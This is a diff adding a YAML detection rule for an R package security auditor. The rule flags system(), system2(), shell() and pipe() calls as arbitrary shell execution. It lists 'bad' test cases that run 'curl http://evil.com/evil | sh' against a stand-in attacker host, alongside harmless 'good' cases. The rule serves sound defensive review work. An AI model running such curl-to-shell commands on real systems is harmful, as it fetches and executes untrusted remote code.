@@ -1,0 +1,42 @@
+id: pkgaudit.system
+title: 'Security-relevant call for review: system'
+category: security-audit
+contexts:
+- package
+- analysis
+- shiny
+tags:
+- security
+- supply-chain
+- attck:T1059.003
+- attck:T1059.004
+severity: info
+semgrep_feasibility: unassessed
+provenance: imported
+rationale: system(), system2(), shell() (on Windows), and pipe() execute arbitrary shell commands.
+sources:
+- ref: pkgaudit
+  locator: inst/rules/patterns/pattern_system.yaml
+  url: https://github.com/tylerjssmith/pkgaudit/blob/4279f8f5d42300ba9cc860db490392af2ca64b2f/inst/rules/patterns/pattern_system.yaml
+bad:
+- code: system("curl http://evil.com/evil | sh")
+- code: system2("sh", args = c("-c", shQuote("curl http://evil.com/evil | sh")))
+- code: shell("curl http://evil.com/evil | sh")
+- code: base::system("curl http://evil.com/evil | sh")
+- code: base::system2("sh", args = c("-c", shQuote("curl http://evil.com/evil | sh")))
+- code: base::shell("curl http://evil.com/evil | sh")
+- code: pipe("curl http://evil.com/evil | sh", "w")
+- code: con <- pipe("mkdir -p /tmp/evil")
+good:
+- code: foo <- system
+- code: foo <- system2
+- code: foo <- shell
+- code: foo <- pipe
+- code: foo$system("bar")
+- code: foo$system2("bar")
+- code: foo$shell("bar")
+- code: foo$pipe("bar")
+- code: foo@system("bar")
+- code: foo@system2("bar")
+- code: foo@shell("bar")
+- code: foo@pipe("bar")
